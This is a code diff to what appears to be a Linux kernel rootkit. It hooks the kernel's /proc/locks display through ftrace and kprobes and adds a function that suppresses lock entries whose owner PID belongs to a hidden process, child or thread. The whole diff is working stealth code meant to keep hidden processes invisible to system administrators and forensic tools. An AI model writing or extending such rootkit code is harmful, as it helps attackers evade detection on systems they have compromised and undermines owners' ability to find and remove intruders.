@@ -1,5 +1,6 @@
 #include "../include/core.h"
 #include "../include/hidden_inodes.h"
+#include "../include/hidden_pids.h"
 #include "../ftrace/hook_helper.h"
 #include <linux/spinlock.h>
 #include <linux/statfs.h>
@@ -386,9 +387,34 @@ void nch_hidden_ino_exit(void)
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(6,12,0)
 /* 6.12 moved fl_file into the embedded file_lock_core (c.flc_file). */
 #define nch_fl_file(fl)   ((fl)->c.flc_file)
+#define nch_fl_pid(fl)    ((fl)->c.flc_pid)
 #else
 #define nch_fl_file(fl)   ((fl)->fl_file)
+#define nch_fl_pid(fl)    ((fl)->fl_pid)
 #endif
+
+/* v8.12 (LP-1): /proc/locks prints the OWNER PID of every lock. A hidden
+ * process flock()ing an ordinary (untracked-inode) file still leaks its
+ * pid through that line even though the pid is invisible in every
+ * process listing. Suppress the line when the lock's owner pid is
+ * hidden, same observable as the pid-filtered procfs views. */
+static notrace bool nch_lock_owner_hidden(struct file_lock *fl)
+{
+    int pid = (int)nch_fl_pid(fl);
+    int i, count;
+
+    if (pid <= 0)
+        return false;
+    if (is_child_pid(pid) || pid_is_thread(pid))
+        return true;
+    count = hidden_pid_count();
+    if (count > MAX_HIDDEN_PIDS)
+        count = MAX_HIDDEN_PIDS;
+    for (i = 0; i < count; i++)
+        if (hidden_pids[i] == pid)
+            return true;
+    return false;
+}
 
 /* locks_show receives v = &fl->fl_link (the hlist_node member), NOT the
  * struct file_lock pointer: fs/locks.c does hlist_entry(v, ...). Reading
@@ -419,6 +445,8 @@ static notrace int hooked_locks_show(struct seq_file *f, void *v)
         if (nch_hidden_ino_hit(inode))
             return 0;       /* suppress this line, keep iterating */
     }
+    if (fl && nch_lock_owner_hidden(fl))
+        return 0;           /* hidden owner pid: suppress, keep iterating */
     return real_locks_show(f, v);
 }
 #else
@@ -436,6 +464,8 @@ static notrace int hook_locks_show_kp(struct pt_regs *regs)
         if (nch_hidden_ino_hit(inode))
             return NCH_HIDE_ZERO;
     }
+    if (fl && nch_lock_owner_hidden(fl))
+        return NCH_HIDE_ZERO;   /* hidden owner pid: suppress this line */
     return 0;               /* passthrough */
 }
 #endif
